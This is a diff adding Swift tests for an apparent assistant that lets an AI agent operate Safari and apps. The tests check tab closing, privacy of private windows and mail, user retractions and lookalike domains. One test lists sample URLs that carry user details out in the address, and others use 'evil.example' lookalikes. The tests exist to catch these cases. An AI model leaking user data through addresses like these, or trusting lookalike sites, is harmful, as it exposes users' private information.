+                safari.pages[0].web.loadHTMLString(html, baseURL: self.u("https://mine.example" + path))
+                safari.pages[0].address = "https://mine.example" + path
+                try await Task.sleep(for: .milliseconds(300))
+            }
+            @MainActor func look(_ n: Int) async { for _ in 0..<n { looks.append(await isIn()) } }
+            try await show("<title>One moment</title><p>Please wait", "/next")
+            await look(4)
+            try await show("<title>Check your phone</title><p>We sent you a code<input name=user_otp>", "/check")
+            await look(3)
+            try await show("<title>One moment</title><p>Please wait", "/next")
+            await look(4)
+            #expect(!looks.contains(true), "a slow page and a code are no reason to go on")
+            try await show("<title>In</title><h1>Hello Ada</h1><a href=/out>Sign out</a>", "/home")
+            await look(2)
+            return looks.last == true
+        })
+        let r = try await session(f).open("https://mine.example/login")
+        #expect(r.text.contains("Hello Ada") && !r.failed && looks.count == 13, "\(r.text) \(looks)")
+    }
+    @Test func theOpenTabIsUsedAndNoSecondOne() async throws {
+        let safari = safari()
+        safari.add(u("https://paper.example/news"))
+        safari.add(u("https://mine.example/start"))
+        safari.add(u("https://secret.example/start"), window: 9, isPrivate: true)
+        try await Task.sleep(for: .milliseconds(300))
+        safari.shown[7] = 1
+        let s = session(front(safari))
+        s.wish = "use my mine tab, the page here and the secret one"
+        #expect(try await s.open("", tab: "").text.contains("The bridge is open again"))
+        #expect(try await s.open("", tab: "mine").text.contains("Hello Ada") && safari.shown[7] == 2 && safari.pages.count == 3)
+        #expect(try await s.open("", tab: "secret").failed)
+        safari.front = 9
+        #expect(try await s.open("", tab: "").text.contains("private window"))
+        #expect(!safari.ran.contains { $0.contains("secret") })
+    }
+    @Test func whatKindOfPageItIs() {
+        func kind(_ a: String, p: Bool = false, n: Bool = false, short: Bool = false, out: Bool = false, into: Bool = false, menu: Bool = false, code: Bool = false) -> SafariSurface.Kind { SignedOut.kind(u(a), password: p, name: n, isShort: short, canLeave: out, canSignIn: into, hasMenu: menu, code: code) }
+        #expect(kind("https://login.microsoftonline.com/common/oauth2/authorize", n: true) == .signIn)
+        #expect(kind("https://login.microsoftonline.com/common/SAS", short: true) == .signIn, "the step with the code")
+        #expect(kind("https://mine.example/verify", short: true, code: true) == .signIn && kind("https://mine.example/news", code: true) == .unclear)
+        #expect(kind("https://shop.example/login", p: true) == .signIn && kind("https://www.facebook.com/", p: true, short: true) == .signIn)
+        #expect(kind("https://forum.example/thread/1", p: true, into: true) == .signedOut, "a field in a corner")
+        #expect(kind("https://it.example.edu/schoolweb", into: true) == .signedOut)
+        #expect(kind("https://shop.example/", out: true, into: true) == .signedIn && kind("https://shop.example/", menu: true) == .signedIn && kind("https://shop.example/", into: true, menu: true) == .signedOut && kind("https://shop.example/") == .unclear)
+    }
+
+    // MARK: Tabs
+
+    private func many(_ s: PretendSafari) async throws {
+        for a in ["https://www.youtube.com/watch?v=1", "https://www.chase.com/", "https://mail.google.com/mail/u/0", "https://paper.example/news", "https://www.youtube.com/watch?v=2"] { s.add(u(a)) }
+        s.add(u("https://secret.example/start"), window: 9, isPrivate: true)
+        try await Task.sleep(for: .milliseconds(400))
+    }
+    @Test func tabsByTheUsersWords() async throws {
+        let safari = safari()
+        try await many(safari)
+        let f = front(safari)
+        #expect(try await f.tabs(.show, "you tube", goal: "go to my YouTube tab").text.contains("2 tabs have that"))
+        #expect(try await f.tabs(.show, "secret", goal: "show the secret one").failed)
+        #expect(try await f.tabs(.next, goal: "").text.contains("next tab") && safari.shown[7] == 2)
+        #expect(try await f.tabs(.close, "paper", goal: "close the YouTube ones").text.contains("hasn't said"))
+        #expect(try await f.tabs(.close, "youtube", goal: "close the You Tube ones").text.hasPrefix("Closed 2 tabs."))
+        #expect(safari.pages.count == 4)
+        safari.shown[7] = 3
+        #expect(try await f.tabs(.close, goal: "close this tab").text == "Closed 1 tab." && !safari.pages.contains { $0.address.contains("paper") })
+    }
+    @Test func onlyWhatTheUserWantsClosed() async throws {
+        let safari = safari()
+        try await many(safari)
+        var asked: [String] = []
+        let f = front(safari, sure: { q, _ in asked.append(q); return false })
+        #expect(try await f.tabs(.close, "youtube", goal: "find the YouTube tab about otters").failed && asked == ["Close the 2 tabs with “youtube” in the title or address?"])
+        #expect(try await f.tabs(.close, goal: "read this page").failed && asked.last == "Close the tab in front of you?")
+        #expect(try await f.tabs(.close, goal: "read this but don't close the tab").failed && asked.count == 3 && safari.pages.count == 6)
+        // Said once, so done once.
+        #expect(try await !f.tabs(.close, goal: "close this tab").failed && safari.pages.count == 5 && asked.count == 3)
+        #expect(try await f.tabs(.close, goal: "close this tab").failed && safari.pages.count == 5 && asked.count == 4)
+        #expect(try await f.tabs(.close, "youtube", goal: "close this tab and find me a video on youtube").failed && asked.count == 5, "another tab than the one they said")
+        #expect(try await f.tabs(.close, goal: "close the github tab").failed && asked.count == 6 && safari.pages.count == 5)
+        // The model may close only what was named, and everything only when they said everything.
+        #expect(try await f.tabs(.close, "youtube", goal: "close all tabs except youtube").failed && asked.count == 7)
+        #expect(try await f.tabs(.close, "the", goal: "close the github tab").failed && safari.pages.count == 5)
+        let before = asked.count
+        #expect(try await f.tabs(.closeAll, goal: "close all open apps").text == "I closed nothing." && asked.count == before + 1 && safari.pages.count == 5)
+        #expect(try await f.tabs(.closeAll, goal: "show me all tabs").text.contains("hasn't said") && asked.count == before + 1)
+        // Whether a tab is open is told only about words of theirs.
+        #expect(try await f.tabs(.show, "chase", goal: "show me the news").text.contains("hasn't said"))
+        #expect(Front.has("Best cooking ideas", "cooking") && !Front.has("Best cooking ideas", "co") && !Front.has("Best cooking ideas", "ok") && Front.has("My You Tube", "youtube") && Front.has("10 recipes", "recipe"))
+    }
+    /// Without a question only what was said as plainly as can be. Everything else is asked about.
+    @Test func thePlainestWordsForClosing() {
+        for s in ["close this tab", "close it", "Close it, please.", "Close the current tab.", "close the tab I'm on", "would you mind closing this tab", "get rid of this tab", "close this page please", "close this tab for me", "close the tab in front of me", "shut this one", "Can you close this tab?", "Ok, close this tab now.", "close this tab and open YouTube", "find me a flight\nLater the user added: close this tab"] { #expect(Words.closings(s) == [.thisTab], "\(s) \(Words.closings(s))") }
+        for s in ["close all my tabs", "Close all browser tabs", "close every single tab", "clear all my tabs", "close all of my open tabs in Safari", "please close all my tabs and open YouTube", "close all the tabs I have open on my computer", "don't close anything\nLater the user added: ok close all the tabs", "I want you to close all tabs. Then search for flights to Rome.", "close all my tabs and play some music on youtube", "close all my tabs, go to github.com."] { #expect(Words.closings(s) == [.allTabs], "\(s) \(Words.closings(s))") }
+        for (s, w, n) in [("close the github tab", "github", 1), ("close the You Tube ones", "youtube", 3), ("close the tabs about cats", "cats", 2), ("close the tab about cats", "cats", 1), ("close github.com", "github.com", 1), ("close the github tab in Safari", "GitHub", 1), ("close the github and the youtube tab", "youtube", 1), ("close the github and the youtube tab", "github", 1), ("Close all my YouTube tabs", "youtube", 3), ("close github\nLater the user added: also close youtube", "github", 1)] { #expect(Words.isNamed(w, in: Words.closings(s), tab: true, count: n), "\(s) \(Words.closings(s))") }
+        for (s, w) in [("quit Spotify", "Spotify"), ("please close the spotify app and open mail", "Spotify"), ("close Safari", "Safari"), ("quit Spotify and Discord", "Discord"), ("Could you quit Discord, please?", "Discord")] { #expect(Words.isNamed(w, in: Words.closings(s), tab: false), "\(s) \(Words.closings(s))") }
+        // Nothing of this is plain.
+        for s in ["find restaurants close to me", "what is the closing time of the library", "what time does the library close", "find a clear explanation of quicksort on youtube", "stop closing my tabs", "take a close look at this page", "clear the cache of this page", "is this shop close by", "what was the closing price of all my stocks", "why are all my tabs gone", "close all tabs except youtube", "close all tabs. don't close youtube", "close all other tabs", "close all tabs in this window", "clear everything", "close everything", "close all open apps", "close the last tab", "close the old tabs", "close these",
+                  "close all my tabs\nLater the user added: no don't close them", "close github\nLater the user added: no, leave it open", "close the github tab, not the youtube one", "quit Spotify but keep Chrome open", "find the github tab and close it", "open issue 42 in Safari, comment fixed and close it", "close this app", "the quit button of this page",
+                  "look up how to quit Safari", "find out how to quit Discord", "remind me to quit Spotify", "how to close this tab", "why did you close this tab", "Did you close all my tabs?", "look up how to close all tabs in Safari", "close all tabs, let YouTube stay open", "close all my tabs, I still need the github one", "close all my tabs. No, this one", "Quit Spotify. Actually, no", "Look at my tabs about the trip and then close all those tabs", "close all those tabs", "close all my tabs\nLater the user added: no", "quit Spotify\nLater the user added: wait", "open issue 42 on github\nLater the user added: close it",
+                  "close all tabs and open the github one", "close all my tabs and open YouTube, leaving GitHub open", "close all my tabs and open YouTube, GitHub stays open", "close all my tabs and open YouTube, GitHub should remain open", "close all my tabs and open YouTube keeping GitHub", "close all my tabs and open YouTube, excluding GitHub", "Close all my tabs and open YouTube. Nevermind.", "close this tab and open my mail when the upload is done", "quit Handbrake and open Photos after the export finishes", "close all tabs and open YouTube tomorrow morning", "quit Slack and Teams tonight", "Close all my tabs and open YouTube. Spare GitHub.", "Close all my tabs and open YouTube. Ignore GitHub.", "Close all my tabs and open YouTube. Oops.", "Close all my tabs and open YouTube... GitHub too", "Quit Spotify and open YouTube. Nah.", "close all my tabs and open YouTube unlike GitHub", "quit it", "kill that", "close this tab and find me a video - or wait", "close all tabs and search for flights in an hour", "close all my tabs, open a new tab", "close one of my github tabs", "close a github tab", "close the tab I opened yesterday", "close the tab playing music", "close my account on this page", "close all open issues on github", "close all tabs but this", "read it and then close the tab", "close it later", "close this tab when the video is over", "should I close this tab", "I want to know how to close this tab", "you can close this tab if you want", "close Spotify and let YouTube stay", "close this github tab"] { #expect(Words.closings(s).isEmpty, "\(s) \(Words.closings(s))") }
+        // And here only what they did say.
+        for (s, w, tab) in [("close the github tab in Safari", "Safari", false), ("close the tab about Notes", "Notes", false), ("close the github tab", "the", true), ("close the github tab", "tab", true), ("close the github tab in safari", "in", true), ("close this tab and find me a video on youtube", "youtube", true)] { #expect(!Words.isNamed(w, in: Words.closings(s), tab: tab), "\(w) in \(s): \(Words.closings(s))") }
+        for s in ["close the github tab", "close github", "close the tab about github"] { #expect(!Words.isNamed("github", in: Words.closings(s), tab: true, count: 2), "one said, two open: \(s)") }
+        for s in ["close all my youtube tabs", "close this account"] { #expect(!Words.closings(s).contains(.thisTab) && !Words.closings(s).contains(.allTabs), "\(s) \(Words.closings(s))") }
+    }
+    /// "Close this tab" means the one in front when it is said, also when it has to wait for its turn.
+    @Test func theTabInFrontWhenTheySayIt() async throws {
+        let safari = safari()
+        try await many(safari)
+        safari.shown[7] = 4
+        let r = try await front(safari).quick(.closeTab, goal: "close this tab") { safari.shown[7] = 1 }
+        #expect(r.done && r.text == "Closed 1 tab." && safari.pages.count == 5 && !safari.pages.contains { $0.address.contains("paper") })
+    }
+    /// Which windows are private can't be told, so new pages get a window of their own, and there is no list. A tab they name is shown at once.
+    @Test func whilePrivateWindowsCantBeTold() async throws {
+        let safari = safari()
+        try await many(safari)
+        let f = front(safari, knowsPrivate: false, sure: { _, _ in Issue.record("asked"); return false }), s = session(f, "look at the page in front of me and at the paper one")
+        safari.shown[7] = 4
+        #expect(try await s.open("", tab: "").text.contains("The bridge"))
+        #expect(try await f.tabs(.show, "paper", goal: "show the paper").text.contains("in front of the user") && safari.isSeen(7))
+        _ = try await s.open("https://paper.example/note")
+        #expect(safari.pages.last?.window == 10, "a window of its own")
+        #expect(try await f.tabs(.list, goal: "what is open").failed)
+    }
+    @Test func theListLeavesOutWhatIsNobodysBusiness() async throws {
+        let safari = safari()
+        try await many(safari)
+        let t = try await front(safari).tabs(.list, goal: "what is open").text
+        #expect(t.contains("\"News\"") || t.contains("“News”"), "\(t)")
+        #expect(!t.contains("chase") && !t.contains("secret") && !t.contains("Private things"), "\(t)")
+        #expect(t.contains("- mail.google.com"), "only the site")
+        #expect(try await front(safari, knowsPrivate: false).tabs(.list, goal: "").failed)
+        #expect(!safari.log.contains("run"), "nothing is read in any of them")
+    }
+    /// "Close all my tabs" is all of them, private ones too, and nobody asks again. Without it said like that, it is asked.
+    @Test func closingAll() async throws {
+        let safari = safari()
+        try await many(safari)
+        #expect(try await front(safari).tabs(.closeAll, goal: "find a recipe").failed && safari.pages.count == 6)
+        var asked = ""
+        let f = front(safari, sure: { q, _ in asked = q; return false })
+        #expect(try await f.tabs(.closeAll, goal: "close everything").text == "I closed nothing." && asked == "Close all 6 tabs in Safari?" && safari.pages.count == 6)
+        asked = ""
+        safari.stuck = true
+        #expect(try await f.closeAll().hasPrefix("Closed 5 of 6 tabs."))
+        safari.stuck = false
+        #expect(try await f.tabs(.closeAll, goal: "close all my tabs").text == "Closed 1 tab." && asked.isEmpty && safari.pages.isEmpty)
+        #expect(try await f.closeAll() == "Safari has no open tabs.")
+        #expect(!safari.log.contains("run"))
+    }
+    @Test func privateWindowsByTheirName() {
+        for n in ["Private Browsing", "Example Domain, Private Browsing"] { #expect(PrivateWindow.isOne(n)) }
+        for n in ["Private Browsing explained", "Example Domain", "", "Ada — Start Page"] { #expect(!PrivateWindow.isOne(n)) }
+    }
+
+    // MARK: Words, sound and switches
+
+    @Test func saidAndDoneWithoutAModel() {
+        let all: [(Words.Quick, [String])] = [
+            (.media(.pause), ["Pause", "pause it", "pause the song that is playing in this browser", "please pause the music", "can you pause this video", "pause the video I'm watching", "stop the music", "pause whatever's playing", "hey, pause the song for a second", "pause the music in the background"]),
+            (.media(.play), ["play", "Resume the video", "unpause it", "play the video again", "continue the music"]),
+            (.media(.next), ["skip this song", "next song", "play the next track", "skip"]), (.media(.previous), ["previous song", "go back to the previous track"]),
+            (.closeAll, ["Close all browser tabs", "close all my tabs", "please close all of the open tabs in Safari", "close every tab", "close all the tabs I have open"]),
+            (.closeTab, ["close this tab", "Close the current tab."]), (.nextTab, ["next tab", "go to the next tab"]), (.previousTab, ["switch to the previous tab"]),
+        ]
+        for (q, some) in all { for s in some { #expect(Words.quick(s) == q, "\(s)") } }
+        for s in ["pause the video and open youtube", "play despacito", "play the song Hello by Adele", "close all tabs except youtube", "close all my YouTube tabs", "continue", "stop", "resume", "start", "next", "skip the introduction", "close the window", "play", "pause the download"].dropLast(2) + ["pause the download"] { #expect(Words.quick(s) == nil, "\(s)") }
+    }
+    @Test func inFrontUnlessTheySayOtherwise() {
+        for s in ["I won't start before Monday, find me a flight", "find a movie I haven't watched yet", "don't play the video", "the page won't open, try another one"] { #expect(Words.background(s) != true, "\(s)") }
+        for s in ["no, let me see it, not in the background", "always show it, except when I ask for the background", "do it on my screen instead of in the background", "stop doing that in the background", "Don't open a new tab, use this one"] { #expect(Words.background(s) == false, "\(s)") }
+        for s in ["what is running in the background", "how is the task in the background going", "is that still working in the background"] { #expect(Words.background(s) == nil, "\(s)") }
+        for s in ["Find me a flight in the background", "in the background, look up the weather", "keep it running in the background", "leave that working in the background", "look up this word, don't open a new tab", "find me a flight, don't open a new tab", "don't open any page"] { #expect(Words.background(s) == true, "\(s)") }
+    }
+    @Test func soundOnlyAsItReallyIs() async throws {
+        var on: Set<pid_t> = [5], pressed = 0
+        func run(_ m: Media, _ does: @escaping () -> Void) async throws -> String { try await Media.run(m, sounding: { on }, press: { pressed += 1; does() }, within: 0.4) }
+        #expect(try await run(.pause) { on = [] } == "Paused." && pressed == 1)
+        #expect(try await run(.pause) { on = [5] } == "Nothing is playing right now." && pressed == 1, "the same key would start something")
+        #expect(try await run(.play) { on = [5] } == "Playing.")
+        #expect(try await run(.play) {} == "It’s playing already." && pressed == 2)
+        #expect(try await run(.pause) {}.contains("still hear"))
+        pressed = 0
+        #expect(try await run(.pause) { on = pressed == 1 ? [5, 6] : [5] }.contains("took it back") && pressed == 2)
+        on = []
+        #expect(try await run(.play) {}.contains("nothing started"))
+    }
+    @Test func aMissingSwitchIsWaitedFor() async throws {
+        let safari = safari()
+        safari.missing = .automation
+        var asked: [Switch] = []
+        let p = PatientSafari({ safari }, turnOn: { w, isOn in
+            asked.append(w)
+            #expect(await !isOn())
+            safari.missing = safari.missing == .automation ? .javascript : nil
+            return await isOn()
+        })
+        let s = try await SafariSurface(u("https://paper.example/news"), bridge: p)
+        #expect(asked == [.automation] && safari.pages.count == 1, "and then the same thing goes on")
+        try await s.settle()
+        #expect(try await s.kind() == .signedOut && asked == [.automation, .javascript])
+        // Not now: said once, and not asked again in this task.
+        safari.missing = .automation
+        let no = PatientSafari({ safari }, turnOn: { w, _ in asked.append(w); return false })
+        for _ in 0..<2 { do { _ = try await no.tabs(); Issue.record("it went on") } catch { #expect("\(error)".contains("isn’t switched on")) } }
+        #expect(asked.count == 3)
+    }
+    /// Of the user's own tasks: only mail and messages that they haven't named, once in a task.
+    @Test func onlyTheirMailIsAskedAbout() async throws {
+        var asked: [String] = []
+        func login(_ wish: String) -> Session.Login {
+            let s = Session(askedByUser: true, front: front(safari()), opener: { _ in throw Failure("nothing opens here") }, ask: { _, _ in false })
+            s.wish = wish
+            return Front.login(isMeant: { s.isMeant($0, $1) }) { k, _, d in asked.append("\(k) \(d)"); return true }
+        }
+        let one = login("look up the order number")
+        #expect(try await one("github.com", "to look", "github.com/ada") && asked.isEmpty)
+        for _ in 0..<2 { #expect(try await one("google.com", "to read", "mail.google.com/mail") && asked == ["safariOnce mail.google.com"]) }
+        #expect(try await one("mine.example", "", "mine.example/messages") && asked.last == "safariOnce mine.example messages")
+        #expect(try await login("look up the order number")("google.com", "to read", "mail.google.com/mail") && asked.count == 3, "each task by itself")
+        #expect(try await login("look up the order number in my email")("google.com", "to read", "mail.google.com/mail") && asked.count == 3)
+        await #expect(throws: Failure.self) { _ = try await one("chase.com", "", "chase.com/") }
+    }
+    /// Nobody can use the permission for Safari by starting our helper.
+    @Test func theHelperWorksForTheAppAlone() {
+        var ends: [Int32] = [-1, -1]
+        #expect(socketpair(AF_UNIX, SOCK_STREAM, 0, &ends) == 0)
+        _ = write(ends[0], "x", 1)
+        #expect(!Peer.isStarter(ends[1]))
+        ends.forEach { close($0) }
+        // Nor by turning into this app after having started it.
+        #expect(Peer.isStillStarter && Peer.version(getppid(), at: 32) == Peer.version(getpid(), at: 36) && Peer.version(1, at: 32) != Peer.version(getpid(), at: 36))
+    }
+    @Test func theVoiceSaysWhatWasReadBefore() {
+        #expect(Session.carried("to look it up · after reading mine.example and google.com") == "after reading mine.example and google.com" && Session.carried("to look it up") == nil)
+    }
+    @Test func appsOnlyByName() {
+        #expect(Front.isNamed("Microsoft Word", in: "open word please") && Front.isNamed("Notes", in: "open my notes app") && !Front.isNamed("Microsoft Word", in: "open microsoft excel") && !Front.isNamed("Terminal", in: "open notes") && !Front.isNamed("Notes", in: "open the notesapp site"))
+        #expect(Front.isNamed("zoom.us", in: "mute me in Zoom") && Front.isNamed("Roblox Studio", in: "press play in roblox studio") && Front.isNamed("ChatGPT", in: "ask chat gpt"))
+        #expect(!Front.isNamed("Messages", in: "there is an error message, close it") && !Front.isNamed("Font Book", in: "close the book") && !Front.isNamed("Photo Booth", in: "open the photo") && !Front.isNamed("QuickTime Player", in: "pause the player"))
+    }
+
+    // MARK: The queue
+
+    /// Between an agent's turn and the user's task: theirs is on at once, and the agent goes on afterwards with the time it had left.
+    @Test func anAgentsTurnStepsAside() async throws {
+        var desk: Desk!, moved: [Bool] = []
+        desk = Desk(file: nil) { j, _ in
+            try? await Task.sleep(for: .seconds(0.4))
+            return .init(state: .done, answer: "")
+        }
+        desk.isFront = { _ in true }
+        desk.turnMoved = { moved.append($0); if !$0 { desk.resumeTurn() } } // as the app does
+        let t = desk.askForScreen(who: "Claude", reason: "to look", minutes: 1)
+        desk.giveScreen(minutes: 1)
+        let until = try #require(desk.turn?.until)
+        #expect(desk.turn?.id == t.id)
+        let a = desk.add("mine", from: "You", byUser: true)
+        try await Task.sleep(for: .milliseconds(200))
+        #expect(desk.isUserWatching && desk.isTurnAside && desk.turn?.isPaused == true && moved == [true])
+        #expect(await desk.wait(a.id, seconds: 3)?.state == .done)
+        #expect(!desk.isTurnAside && desk.turn?.id == t.id && desk.turn?.isPaused == false && moved == [true, false] && desk.turn!.until!.timeIntervalSince(until) > 0.3)
+        // One that only waits isn't even asked about meanwhile.
+        desk.takeBack()
+        let b = desk.add("mine again", from: "You", byUser: true)
+        try await Task.sleep(for: .milliseconds(100))
+        let n = desk.askForScreen(who: "Codex", reason: "to look", minutes: 1)
+        #expect(desk.isUserWatching && desk.question == nil && desk.turn(n.id)?.state == .waiting)
+        #expect(await desk.wait(b.id, seconds: 3)?.state == .done)
+        #expect(desk.question?.kind == .screen)
+    }
+    /// One that goes on out of sight right away doesn't hold it up.
+    @Test func anAgentsTurnGoesOnBesideAHiddenTask() async throws {
+        var desk: Desk!, isOver = false
+        desk = Desk(file: nil) { j, _ in
+            if j.goal == "hidden" { while !isOver { try? await Task.sleep(for: .milliseconds(20)) } } else { try? await Task.sleep(for: .milliseconds(200)) }
+            return .init(state: .done, answer: "")
+        }
+        desk.isFront = { $0.goal != "hidden" }
+        desk.turnMoved = { if !$0 { desk.resumeTurn() } }
+        desk.giveScreen(minutes: 1)
+        let t = desk.askForScreen(who: "Claude", reason: "to look", minutes: 1)
+        let a = desk.add("front", from: "You", byUser: true), b = desk.add("hidden", from: "You", byUser: true, after: a.id)
+        try await Task.sleep(for: .milliseconds(100))
+        #expect(desk.isTurnAside)
+        #expect(await desk.wait(a.id, seconds: 3)?.state == .done)
+        try await Task.sleep(for: .milliseconds(300))
+        #expect(desk.job(b.id)?.state == .working && !desk.isTurnAside && desk.turn(t.id)?.isPaused == false)
+        isOver = true
+        #expect(await desk.wait(b.id, seconds: 3)?.state == .done)
+    }
+    @Test func aQuestionThatAnswersItself() async throws {
+        var isThere = false
+        let desk = Desk(file: nil) { _, _ in .init(state: .done, answer: "") }
+        desk.looksEvery = 0.05
+        async let yes = desk.ask(.yourTurn, who: "Understudy", "I’ll go on once you’re in.", "example.edu", until: { isThere })
+        try await Task.sleep(for: .milliseconds(200))
+        #expect(desk.question?.kind == .yourTurn)
+        isThere = true
+        #expect(try await yes && desk.question == nil)
+    }
+}
+
+/// What the user's own words already say, so that nobody asks them again.
+@Suite struct MeantTests {
+    private func u(_ s: String) -> URL { URL(string: s)! }
+    @Test func sitesTheyName() {
+        for (s, w) in [("youtube.com", "open up Sam's newest video on YouTube"), ("github.com", "look at my GitHub"), ("ebay.com", "check my orders on ebay"), ("netflix.com", "play something on netflix"), ("mine.example", "go to mine.example"), ("example.org", "open example dot org"), ("bestbuy.com", "how much is it at Best Buy?")] { #expect(Meant.names(s, in: w), "\(s) in \(w)") }
+        // Anybody can have a site that is called like something people say.
+        for (s, w) in [("weather.com", "how is the weather"), ("recipes.com", "find me some recipes"), ("evil.example", "open evil"), ("mail.com", "read my mail"), ("netflix.evil.example", "open netflix"), ("notgithub.com", "open github"), ("github.io", "open github"), ("youtube.com", "find a video, but not on youtube"), ("mine.example", "open mine.example.org")] { #expect(!Meant.names(s, in: w), "\(s) in \(w)") }
+    }
+    /// What they have said last wins, for sites and apps as well as for mail.
+    @Test func whatTheyTookBack() {
+        let later = "\nLater the user added: "
+        for w in ["never mind GitHub, just the weather", "forget about GitHub", "actually don't use github", "nvm github, find it on npm", "not on GitHub", "skip GitHub please", "leave github out of it", "no, not GitHub", "nvm just open the weather", "use npm instead of github"] {
+            #expect(!Meant.names("github.com", in: "look it up on github" + later + w) && !Meant.names("github.com", in: "look it up on github" + later + w, closely: true), "\(w)")
+        }
+        for w in ["don't sign out of GitHub", "do not post anything on GitHub", "don't forget to look at the newest one", "nvm just open the newest one", "just the first page", "the one with the most stars, not the others"] { #expect(Meant.names("github.com", in: "look it up on github" + later + w), "\(w)") }
+        #expect(!Meant.names("github.com", in: "check my github, actually nvm just open the weather") && Meant.names("weather.com", in: "check my github, nvm go to weather.com") && Meant.names("github.com", in: "find the flight, nvm open my github"))
+        #expect(Meant.names("github.com", in: "never mind GitHub, just the weather" + later + "ok, look at GitHub too"))
+        #expect(Meant.names("telorix.com", in: "find me a table at telorix in the background and show it once it's booked, actually nvm just open up the page where telorix takes bookings"))
+        #expect(!Meant.app("Notes", in: "write it in my notes" + later + "never mind the notes, just tell me") && Meant.app("Notes", in: "write it in my notes" + later + "don't delete any notes"))
+        let mail = u("https://mail.google.com/mail/u/0/")
+        for w in ["never mind Gmail, just the weather", "forget my mail", "nvm just open the weather", "leave my inbox alone"] { #expect(!Meant.messages(at: mail, in: "check my gmail" + later + w), "\(w)") }
+        #expect(Meant.messages(at: mail, in: "don't forget to check my mail") && Meant.messages(at: mail, in: "look at my newest mail, nvm open the one from Bob") && !Meant.messages(at: mail, in: "check my mail, nvm just open the weather"))
+    }
+    /// Before it gets to know what was read elsewhere.
+    @Test func sitesTheySendATaskTo() {
+        for (s, w) in [("github.com", "check my github"), ("netflix.com", "put it on netflix"), ("nimbus.com", "enter it at nimbus"), ("nimbus.net", "enter it at nimbus.net"), ("docs.google.com/forms", "fill in the google form")] { #expect(Meant.names(s, in: w, closely: true), "\(s) in \(w)") }
+        for (s, w) in [("nimbus.com", "summarize the email from Nimbus"), ("nimbus.net", "enter it at nimbus"), ("github.net", "open github"), ("sites.google.com", "search google for it")] { #expect(!Meant.names(s, in: w, closely: true), "\(s) in \(w)") }
+        #expect(!Meant.names("github.net", in: "check my github"))
+    }
+    @Test func messagesTheyAskFor() {
+        for (a, w) in [("https://mail.google.com/mail/u/0", "is there something new in my inbox"), ("https://mail.google.com/mail", "open gmail"), ("https://outlook.office.com/mail/", "summarize the email from Grace"), ("https://web.whatsapp.com/", "open whatsapp"), ("https://www.instagram.com/direct/inbox/", "answer my DMs on instagram"), ("https://discord.com/channels/1", "what did they say on discord")] { #expect(Meant.messages(at: u(a), in: w), "\(a) \(w)") }
+        for (a, w) in [("https://mail.google.com/mail", "open google docs"), ("https://mail.google.com/mail", "find the newest video, don't look at my mail"), ("https://www.instagram.com/direct/inbox/", "open instagram"), ("https://web.whatsapp.com/", "read the news"), ("https://mail.google.com/mail", "answer the messages on discord")] { #expect(!Meant.messages(at: u(a), in: w), "\(a) \(w)") }
+        #expect(Meant.messages(app: "Mail", in: "read my newest email") && Meant.messages(app: "Messages", in: "text Grace that I'm late") && Meant.messages(app: "Messages", in: "Text Grace that I'm late") && !Meant.messages(app: "Mail", in: "open my notes") && !Meant.messages(app: "Messages", in: "there is an error, look at it"))
+        let mail = u("https://mail.google.com/mail/u/0/"), dms = u("https://www.instagram.com/direct/inbox/")
+        for w in ["find the email address of the dean", "sign me up for the newsletter", "what's the weather outlook for tomorrow", "find it in my mail\nLater the user added: don't look in my mail"] { #expect(!Meant.messages(at: mail, in: w), "\(w)") }
+        for w in ["what does this error message mean", "open chat gpt and ask it for a joke", "read my messages\nLater the user added: no, not my messages"] { #expect(!Meant.messages(at: dms, in: w) && !Meant.messages(app: "Messages", in: w), "\(w)") }
+        // What isn't to be done with them takes no yes back, and what isn't to be looked at does.
+        for w in ["read my mail\nLater the user added: don't send any emails", "summarize my inbox\nLater the user added: but don't delete any mails", "summarize my mail\nLater the user added: do not reply to the email yet", "summarize my mail\nLater the user added: don't be so slow, just check the mail"] { #expect(Meant.messages(at: mail, in: w), "\(w)") }
+        for w in ["read my mail\nLater the user added: stay out of my inbox", "read my mail\nLater the user added: no, not my mail", "read my mail\nLater the user added: I don't want you to read my emails", "read my mail\nLater the user added: leave my inbox alone"] { #expect(!Meant.messages(at: mail, in: w), "\(w)") }
+        #expect(Meant.messages(at: dms, in: "check my DMs\nLater the user added: never message anyone"))
+        for w in ["find the invoice\nLater the user added: it's in my mail", "summarize my mail\nLater the user added: don't tell me about the mails from Bob", "don't look in my mail\nLater the user added: ok, look in my mail"] { #expect(Meant.messages(at: mail, in: w), "\(w)") }
+    }
+    @Test func appsTheyMean() {
+        #expect(Meant.app("Notes", in: "write it down for me") && Meant.app("Microsoft Excel", in: "make a spreadsheet of it") && Meant.app("TextEdit", in: "open textedit") && !Meant.app("Notes", in: "find a flight") && !Meant.app("Script Editor", in: "summarize this"))
+    }
+    /// An address may carry only what they have said themselves.
+    @Test func whatAnAddressTells() {
+        let w = "find flights to Lisbon in March under 300 dollars"
+        for a in ["https://a.example/search?q=flights+to+lisbon", "https://a.example/flights/lisbon/march?page=2", "https://www.a.example/", "https://a.example/news"] { #expect(Meant.isSaid(u(a), in: w), "\(a)") }
+        for a in ["https://a.example/search?q=flights+ada", "https://lisbon-4711.a.example/", "https://a.example/news?a=12&b=34", "https://a.example/?q=%25", "https://a.example:8443/", "https://ada@a.example/", "https://a.example/flights#ada", "https://a.example/5551234", "https://a.example/l/i/s/b/o/n"] { #expect(!Meant.isSaid(u(a), in: w), "\(a)") }
+    }
+    @Test func whatIsTheirsAlone() {
+        for a in ["https://www.youtube.com/watch?v=x", "https://en.wikipedia.org/wiki/Bridge", "https://www.google.com/search?q=bridge", "https://www.amazon.com/dp/B0"] { #expect(!Meant.isPersonal(u(a)), "\(a)") }
+        for a in ["https://www.youtube.com/feed/history", "https://docs.google.com/document/1", "https://www.google.com/drive", "https://www.amazon.com/your-orders/orders", "https://mine.example/", "https://github.com/ada", "https://mail.google.com/mail", "https://www.amazon.com/a/addresses", "https://www.amazon.com/cpe/yourpayments/wallet", "https://www.amazon.com/progress-tracker/package", "https://www.airbnb.com/trips/v1", "https://www.booking.com/mytrips.html"] { #expect(Meant.isPersonal(u(a)), "\(a)") }
+        // Without a sign of an account only what its address says.
+        for a in ["https://mine.example/", "https://support.google.com/x", "https://a.example/best-pancakes-you-will-ever-make/", "https://a.example/my-favorite-pancakes/", "https://a.example/2026/12/a-short-history-of-pancakes", "https://a.example/road-trip-lisbon", "https://a.example/history/rome", "https://www.example.edu/library", "https://docs.github.com/en/x", "https://acme.zendesk.com/hc/en-us/articles/1"] { #expect(!Meant.isPersonal(u(a), isSignedIn: false), "\(a)") }
